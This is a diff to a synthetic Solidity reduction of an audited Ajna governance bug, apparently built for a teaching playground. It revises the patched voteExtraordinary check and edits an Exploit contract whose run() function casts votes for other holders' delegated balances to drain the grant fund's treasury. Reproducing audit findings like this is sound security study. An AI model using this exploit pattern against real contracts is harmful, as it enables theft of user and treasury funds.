@@ -3,9 +3,9 @@ pragma solidity ^0.8.24;
 
 /*  Ajna — extraordinary proposal votes any delegated account (Trail of Bits)
     SYNTHETIC, cheatcode-free reduction for the EVM Playground.
-    The account argument is removed. voteExtraordinary(uint256) counts only
-    msg.sender's delegated balance, as Ajna shipped in commit d4749c5.
-    The attacker still sends the old selector through IVoteExtraordinary. */
+    voteExtraordinary(account_, proposalId_) now requires account_ ==
+    msg.sender, so a caller counts only its own delegated balance. This is
+    the effect of Ajna's fix in commit d4749c5, which votes msg.sender. */
 
 contract AjnaToken {
     mapping(address => uint256) public balanceOf;
@@ -59,9 +59,9 @@ contract GrantFund {
         proposals[id].amount = amount;
     }
 
-    function voteExtraordinary(uint256 proposalId_) external returns (uint256 votesCast_) {
-        votesCast_ = _extraordinaryFundingVote(msg.sender, proposalId_); // FIX: only msg.sender's delegated balance is counted
-        // account_ is removed: a caller cannot name another holder.
+    function voteExtraordinary(address account_, uint256 proposalId_) external returns (uint256 votesCast_) {
+        require(account_ == msg.sender, "account is not caller"); // FIX: a caller votes only its own delegated balance
+        votesCast_ = _extraordinaryFundingVote(account_, proposalId_);
     }
 
     function _extraordinaryFundingVote(address account_, uint256 proposalId_) internal returns (uint256 votesCast_) {
@@ -104,17 +104,11 @@ contract Exploit {
 
     function run() external {
         proposalId = fund.proposeExtraordinary(msg.sender, STOLEN); // S1
-        IVoteExtraordinary(address(fund)).voteExtraordinary(address(alice), proposalId); // S2
-        IVoteExtraordinary(address(fund)).voteExtraordinary(address(bob), proposalId);
+        fund.voteExtraordinary(address(alice), proposalId); // S2
+        fund.voteExtraordinary(address(bob), proposalId);
         fund.executeExtraordinary(proposalId); // S5
         require(token.balanceOf(msg.sender) == STOLEN, "treasury not stolen"); // S6
         require(token.balanceOf(address(fund)) == 0, "treasury remains");
         require(msg.sender != address(alice) && msg.sender != address(bob), "holders voted themselves");
     }
-}
-
-// The pre-fix selector. The attacker still sends voteExtraordinary(address,uint256);
-// the patched GrantFund no longer exposes that function.
-interface IVoteExtraordinary {
-    function voteExtraordinary(address account_, uint256 proposalId_) external returns (uint256);
 }
